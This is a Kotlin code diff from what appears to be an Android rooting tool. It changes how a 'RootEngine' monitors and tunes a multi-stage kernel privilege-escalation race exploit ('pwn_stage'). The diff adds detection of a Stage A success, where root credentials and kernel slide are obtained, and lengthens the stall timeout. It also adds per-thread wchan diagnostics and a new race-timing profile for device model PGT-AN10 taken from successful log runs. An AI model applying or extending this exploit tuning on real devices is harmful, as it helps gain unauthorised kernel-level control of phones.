@@ -1047,6 +1047,11 @@ object RootEngine {
             // 不对，有限次自动重启重试比直接判失败更有效（MAA 18:34 日志实证：
             // RACEPOST root=1 + STEP_ROOT stage=1 已命中，却因二次采样终止）。
             var quarantineRetries = 0
+            // 【2026-12-21 PGT-AN10】Stage A 跑通后会进入第二个 attempt 准备 Stage B，
+            // 这段准备过程没有任何进度行（pwn_stage 的 make_window_holder / aux 线程
+            // 都不打印），旧看门狗按普通 20s 停滞直接 kill，把已拿到的 cred/slide 一起
+            // 丢了。这里单独记住 Stage A 已就绪，放宽阈值并扩大进度行匹配范围。
+            var stageAReady = false
             while (System.currentTimeMillis() < deadline) {
                 val terminal = execSafe(
                     "grep -aE 'PWN_SUCCESS|PWN_FAILED|STEP_ALL_FAILED|QUARANTINE|STAGEA_INVALID' $DEV/pwn_auto.log | tail -1"
@@ -1078,8 +1083,14 @@ object RootEngine {
                     if (fatalOnMiss) throw IllegalStateException(terminal)
                     return false
                 }
+                val stageAMark = execSafe("grep -aE 'STAGEA_READY' $DEV/pwn_auto.log | tail -1").trim()
+                if (stageAMark.isNotEmpty() && !stageAReady) {
+                    stageAReady = true
+                    onProgress("Stage A 已完成（root=1，cred/sqes/slide 已拿到），等待 Stage B 二次竞态…")
+                    lastChange = System.currentTimeMillis()
+                }
                 val latest = execSafe(
-                    "grep -aE 'STEP SCAN|STEP attempt|STEP_ROOT|STAGEA' $DEV/pwn_auto.log | tail -1"
+                    "grep -aE 'STEP SCAN|STEP attempt|STEP_ROOT|STAGEA|STEPB|STEPCAPS' $DEV/pwn_auto.log | tail -1"
                 ).trim()
                 if (latest != lastProgress) {
                     val a = attemptOf(latest)
@@ -1091,12 +1102,26 @@ object RootEngine {
                     lastProgress = latest
                     lastChange = System.currentTimeMillis()
                 }
-                if (lastProgress.isNotEmpty() && System.currentTimeMillis() - lastChange > stallLimitMs) {
+                // Stage A 已就绪时放宽到 60 秒：这段在准备 Stage B 的 holder / aux，
+                // 不打印进度行，20 秒误杀会丢掉整条链最难的成果。
+                val effectiveStallMs = if (stageAReady) 60_000L else stallLimitMs
+                if (lastProgress.isNotEmpty() && System.currentTimeMillis() - lastChange > effectiveStallMs) {
                     killPwn()
-                    val tail = execSafe("tail -n 20 $DEV/pwn_auto.log 2>/dev/null").trim()
-                    onProgress("进度停滞诊断:\n$tail")
+                    val tail = execSafe("tail -n 30 $DEV/pwn_auto.log 2>/dev/null").trim()
+                    // 抓线程等待点：不需要重编 payload 就能定位卡在 accept / futex / race 的哪一步。
+                    val wchan = execSafe(
+                        "P=${'$'}(pgrep -x pwn_stage | head -1); " +
+                            "[ -z \"${'$'}P\" ] && echo NO_PWN || " +
+                            "(echo pid=${'$'}P; cat /proc/${'$'}P/wchan 2>/dev/null; echo; " +
+                            "for t in /proc/${'$'}P/task/*/wchan; do echo -n \"${'$'}t=\"; " +
+                            "cat ${'$'}t 2>/dev/null; echo; done)"
+                    ).trim()
+                    onProgress("进度停滞诊断:\n$tail\n--- 线程等待点 ---\n$wchan")
                     throw IllegalStateException(
-                        "提权进度停滞超过 ${stallLimitMs / 1000} 秒（停在 $lastProgress），已终止，避免卡死导致重启" +
+                        (if (stageAReady)
+                            "已进入 Stage A（root=1，cred/sqes/slide 已拿到）但 Stage B 未推进"
+                        else "提权进度停滞超过 ${effectiveStallMs / 1000} 秒") +
+                            "（停在 $lastProgress），已终止，避免卡死导致重启" +
                         if (tail.isNotEmpty()) "\n--- pwn_auto.log 尾部 ---\n$tail" else ""
                     )
                 }
@@ -1148,6 +1173,15 @@ object RootEngine {
             val p90 = listOf(
                 profile("2,3,6,4", "84,88,92", "90GT {2,3,6,4} delay=84/88/92 (本机 12:57 成功点 84+lead2000)")
             )
+            // 【2026-12-21 PGT-AN10 08:01 日志】全量扫描 attempt=44 首次跑通 Stage A：
+            // old=0 morph=5 v=6 q=4 + delay=56 + lead=5000/qlag=0（RACEPOST root=1，
+            // STAGEA_READY cred/sqes/slide 全拿到）。该组合此前不在任何 FAST profile 里，
+            // 每次都要空跑到全量才碰到。把 56 的邻域放到 PGT 首位，5 个 delay（奇数）
+            // 保证 8 个 pass 内每个 delay 都轮遍全部 8 组 lead/qlag。
+            val pgt = listOf(
+                profile("0,5,6,4", "52,56,60,64,68", "PGT-AN10 {0,5,6,4} delay=52/56/60/64/68 (08:01 Stage A 命中 56+lead5000)"),
+                profile("2,3,6,4", "84,88,92", "90GT {2,3,6,4} delay=84/88/92 (12:57 成功点)")
+            )
             // 5.10（ALI-AN00/parrot，骁龙 6 Gen 1 = 4×A78@2.2G + 4×A55@1.8G，
             // cpu0-3 小核 / cpu4-7 大核，无超大核）：143204 竞态从未命中过，
             // 但 16:37 全量日志里 combo 23 {2,3,4,7} + delay=52 + qlag=2000 曾到
@@ -1178,7 +1212,8 @@ object RootEngine {
                 info.model == "ALI-AN00" || board == "parrot" -> p510
                 info.model == "MAA-AN00" -> p100
                 info.model == "ELI-AN00" -> p200
-                info.model in setOf("MAG-AN00", "PGT-AN10") || board == "kalama" -> p90
+                info.model == "PGT-AN10" -> pgt
+                info.model == "MAG-AN00" || board == "kalama" -> p90
                 // 未知机型没有专属已验证组合，用最通用的 90GT/200 各一组快速试，
                 // 仍不命中就进全量，避免拼一长串别人的列表。
                 else -> listOf(
